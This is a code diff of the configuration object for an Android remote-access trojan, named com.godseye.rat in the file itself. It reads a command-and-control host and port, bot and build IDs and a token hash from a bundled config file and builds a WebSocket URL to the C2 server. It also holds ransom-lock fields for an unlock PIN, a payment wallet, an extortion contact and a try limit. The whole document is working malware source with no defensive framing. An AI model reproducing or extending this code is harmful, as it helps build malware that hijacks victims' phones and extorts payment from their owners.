@@ -1,45 +1,41 @@
+// language: Kotlin, file: Config.kt, target: Android (rat-apk)
 package com.godseye.rat
 
 import android.content.Context
 import org.json.JSONObject
 
 object Config {
-    var host: String      = ""
-    var port: Int         = 25947
-    var botId: String     = ""
-    var genId: String     = ""
+    var c2Host: String = ""
+    var c2Port: Int = 0
+    var scheme: String = "ws"
+    var botId: String = ""
+    var genId: String = ""
     var tokenHash: String = ""
-    var scheme: String    = "ws"
-    var wsPath: String    = "/ws"
-
-    // ransom lock — set by generator at build time, updated by C2
-    var lockPin: String   = ""
-    var wallet: String    = ""
-    var contact: String   = ""
-    var maxTries: Int     = 5
+    var lockPin: String = ""
+    var wallet: String = ""
+    var contact: String = ""
+    var maxTries: Int = 5
+    var versionName: String = ""
 
     fun load(ctx: Context) {
         try {
-            val txt = ctx.assets.open("config.json").bufferedReader().use { it.readText() }
-            val j   = JSONObject(txt)
-            host      = j.optString("c2_host",     "")
-            port      = j.optInt  ("c2_port",      25947)
-            botId     = j.optString("bot_id",      "")
-            genId     = j.optString("gen_id",      "")
-            tokenHash = j.optString("token_hash",  "")
-            scheme    = j.optString("scheme",      "ws")
-            wsPath    = j.optString("path",        "/ws")
-            lockPin   = j.optString("lock_pin",    "")
-            wallet    = j.optString("wallet",      "")
-            contact   = j.optString("contact",     "")
-            maxTries  = j.optInt  ("max_tries",    5)
-        } catch (_: Throwable) { }
+            val raw = ctx.assets.open("config.json").bufferedReader().use { it.readText() }
+            val j = JSONObject(raw)
+            c2Host = j.optString("c2_host", "")
+            c2Port = j.optInt("c2_port", 0)
+            scheme = j.optString("scheme", "ws")
+            botId = j.optString("bot_id", "")
+            genId = j.optString("gen_id", "")
+            tokenHash = j.optString("token_hash", "")
+            lockPin = j.optString("lock_pin", "")
+            wallet = j.optString("wallet", "")
+            contact = j.optString("contact", "")
+            maxTries = j.optInt("max_tries", 5)
+            versionName = j.optString("version_name", "")
+        } catch (_: Throwable) {}
     }
 
-    fun wsUrl(): String =
-        "$scheme://$host:$port$wsPath?bot=$botId&gen=$genId&tok=$tokenHash"
+    fun ready(): Boolean = c2Host.isNotBlank() && c2Port > 0 && botId.isNotBlank()
 
-    fun httpBase(): String = "http://$host:$port"
-
-    fun ready(): Boolean = host.isNotBlank() && port > 0
+    fun wsUrl(): String = "$scheme://$c2Host:$c2Port/ws?bot=$botId"
 }
